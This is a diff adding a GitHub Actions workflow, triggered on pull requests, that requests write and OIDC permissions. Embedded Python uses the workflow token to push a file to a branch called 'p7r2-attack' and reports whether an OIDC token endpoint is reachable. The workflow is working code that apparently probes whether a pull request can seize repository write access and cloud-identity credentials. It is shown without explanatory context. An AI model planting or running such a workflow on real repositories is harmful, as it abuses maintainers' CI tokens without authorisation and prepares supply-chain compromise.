@@ -1,0 +1,32 @@
+name: pr-writer
+on:
+  pull_request:
+permissions:
+  contents: write
+  id-token: write
+jobs:
+  w:
+    runs-on: ubuntu-latest
+    steps:
+      - name: control
+        env:
+          GH_TOKEN: ${{ github.token }}
+          REPO: ${{ github.repository }}
+        run: |
+          python3 - <<'PYEOF'
+          import os, json, base64, urllib.request
+          tok = os.environ['GH_TOKEN']; repo = os.environ['REPO']
+          body = json.dumps({'message': 'p7r2 control', 'content': base64.b64encode(b'control\n').decode(),
+                             'branch': 'p7r2-attack'}).encode()
+          req = urllib.request.Request('https://api.github.com/repos/' + repo + '/contents/p7r2-control.txt',
+                                       data=body, method='PUT',
+                                       headers={'Authorization': 'Bearer ' + tok,
+                                                'Accept': 'application/vnd.github+json',
+                                                'User-Agent': 'p7r2'})
+          try:
+              print('PUT control', urllib.request.urlopen(req).status)
+          except urllib.error.HTTPError as e:
+              print('PUT control', e.code)
+          u = os.environ.get('ACTIONS_ID_TOKEN_REQUEST_URL')
+          print('OIDC_AVAILABLE', 'yes' if u else 'no')
+          PYEOF
